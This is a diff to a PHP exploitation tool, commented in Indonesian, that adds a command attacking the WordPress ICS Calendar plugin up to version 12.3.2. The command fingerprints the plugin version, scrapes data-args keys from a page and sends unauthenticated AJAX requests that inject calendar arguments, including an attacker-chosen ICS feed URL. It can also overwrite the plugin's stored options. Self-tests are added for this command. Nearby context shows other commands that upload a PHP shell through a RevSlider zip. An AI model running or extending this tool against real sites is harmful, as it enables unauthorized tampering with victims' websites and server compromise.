@@ -275,6 +275,71 @@ function cmd_exploit(Http $h, array $opts) {
     record('shell', $shell);
 }
 
+/**
+ * ICS Calendar <= 12.3.2 (fixed 12.4.0): unauth AJAX args injection.
+ * Cari data-args key di halaman -> POST r34ics_ajax js_args[args][...] -> cek marker di judul kalender.
+ * Opsional --ics-url (feed ICS external), --overwrite (print+ajax_key -> timpa opsi r34ics_ajax_args_<key>).
+ */
+function cmd_ics(Http $h, array $opts) {
+    head('ICS CALENDAR (<= 12.3.2)');
+    $ver = ics_version($h);
+    if ($ver !== null) {
+        record('ics_version', $ver);
+        if (!ics_ver_vuln($ver)) {
+            bad('ics-calendar ' . $ver . ' sudah ditambal (butuh <= 12.3.2; fixed 12.4.0)');
+            exit(1);
+        }
+        ok('ics-calendar ' . $ver . ' -> rentan (fixed 12.4.0, rilis 2026-12-31)');
+    } else {
+        warn('versi ics-calendar tidak kebaca dari readme.txt (lanjut coba; bisa paksa --args-key)');
+    }
+
+    $keys = [];
+    if (!empty($opts['args_key'])) {
+        $k = strtolower(trim((string) $opts['args_key']));
+        if (!ics_valid_key($k)) { bad('--args-key harus hex 8-64 char (lihat data-args di HTML)'); exit(1); }
+        $keys = [$k];
+    } else {
+        $page = !empty($opts['page']) ? (string) $opts['page'] : '/';
+        $pr = $h->request($h->u($page));
+        $keys = ics_extract_keys($pr['body']);
+        dim('halaman ' . $page . ' (code ' . $pr['code'] . ', ' . strlen((string) $pr['body']) . ' byte): ' . count($keys) . ' data-args key');
+    }
+    if (!$keys) {
+        bad('data-args key ICS Calendar tidak ketemu (pakai --page PATH halaman berisi kalender, atau --args-key HEX)');
+        exit(1);
+    }
+
+    $marker = ($opts['title'] !== null && $opts['title'] !== '') ? (string) $opts['title'] : ics_marker();
+    $inject = ['title' => $marker];
+    $inject['view'] = ($opts['view'] !== null && $opts['view'] !== '') ? (string) $opts['view'] : 'month';
+    if (!empty($opts['ics_url'])) $inject['url'] = (string) $opts['ics_url'];
+
+    $hitKey = null; $d = '';
+    foreach ($keys as $key) {
+        if (ics_inject_check($h, $key, $inject, $marker, $d)) {
+            $hitKey = $key;
+            ok('args injection OK (key ' . $key . '): ' . $d);
+            record('ics_inject', ['key' => $key, 'marker' => $marker, 'inject' => array_keys($inject)]);
+            break;
+        }
+        warn('key ' . $key . ' tidak kena (' . $d . ')');
+    }
+    if (!$hitKey) { bad('args injection gagal di semua key'); exit(1); }
+
+    if (!empty($opts['ics_overwrite'])) {
+        $ov = $inject;
+        $ov['print'] = 'true';
+        $ov['ajax_key'] = $hitKey;
+        $d2 = '';
+        $r2 = ics_ajax($h, $hitKey, $ov, $d2);
+        $hasPrint = has((string) $r2['body'], 'r34ics-print-button');
+        $hasPrint ? ok('opsi r34ics_ajax_args_' . $hitKey . ' ditimpa (print button muncul; ' . $d2 . ')')
+                  : warn('overwrite: print button tidak muncul (' . $d2 . ')');
+        record('ics_overwrite', ['key' => $hitKey, 'print_button' => $hasPrint]);
+    }
+}
+
 /** tabel teks rata kolom (string dipotong maks $clip). */
 function print_table_rows(array $cols, array $rows, array $clip = []) {
     global $G;
@@ -1080,6 +1145,21 @@ function cmd_selftest() {
     $okLafRel ? ok('laf_uploads_rel OK (root, subdir /blog, fallback)') : bad('laf_uploads_rel salah');
     foreach (['cache-preview.json', 'run.php', 'payload.php', 'laf_out.txt'] as $fx) @unlink($lafDir . DIRECTORY_SEPARATOR . $fx);
     @rmdir($lafDir);
+    // 6e) ics-calendar (<= 12.3.2): versi, extract data-args hex, field js_args[args][...], marker
+    $icsHtml = '<div class="r34ics-ajax-container loading" data-args="4829ba1ad6059088cf90be2bfa5089bd60fa71de">&nbsp;</div>'
+        . '<div data-args="zzzz" class="r34ics-ajax-container"></div>'
+        . '<p data-args="lain"></p>';
+    $icsKeys = ics_extract_keys($icsHtml);
+    $icsFields = ics_ajax_fields('4829ba1ad6059088cf90be2bfa5089bd60fa71de', ['title' => 'M', 'view' => 'month', 'url' => 'http://x/f.ics']);
+    $okIcs = ics_ver_vuln('12.3.2') === true && ics_ver_vuln('12.4.0') === false && ics_ver_vuln('12.4.1') === false
+        && ics_ver_vuln(null) === null && ics_ver_vuln('') === null
+        && count($icsKeys) === 1 && $icsKeys[0] === '4829ba1ad6059088cf90be2bfa5089bd60fa71de'
+        && ics_valid_key('4829ba1ad6059088cf90be2bfa5089bd60fa71de') && !ics_valid_key('args') && !ics_valid_key('abc')
+        && ($icsFields['action'] ?? '') === 'r34ics_ajax' && ($icsFields['subaction'] ?? '') === 'display_calendar'
+        && ($icsFields['js_args[args][title]'] ?? '') === 'M' && ($icsFields['js_args[args][url]'] ?? '') === 'http://x/f.ics'
+        && has(ics_marker(), 'BBHX-ICS-');
+    $okIcs ? ok('ics-calendar builder OK (versi <= 12.3.2 rentan / 12.4.0 aman, extract data-args hex, field js_args[args][...], marker)')
+        : bad('ics-calendar builder: ' . json_encode([$icsKeys, $icsFields, ics_ver_vuln('12.3.2'), ics_ver_vuln('12.4.0')]));
     // 7) revslider zip: cuma 1 entry revslider/<shell>
     $rz = revslider_zip_file('bbhx.php');
     $okRz = $rz && is_file($rz);
@@ -1110,6 +1190,7 @@ function cmd_selftest() {
         'gravityforms'     => ['version' => '3.2.1'],
         'wp-rocket'        => ['version' => '3.24.1'],
         'locateandfilter'  => ['version' => '1.7'],
+        'ics-calendar'     => ['version' => '12.3.2'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
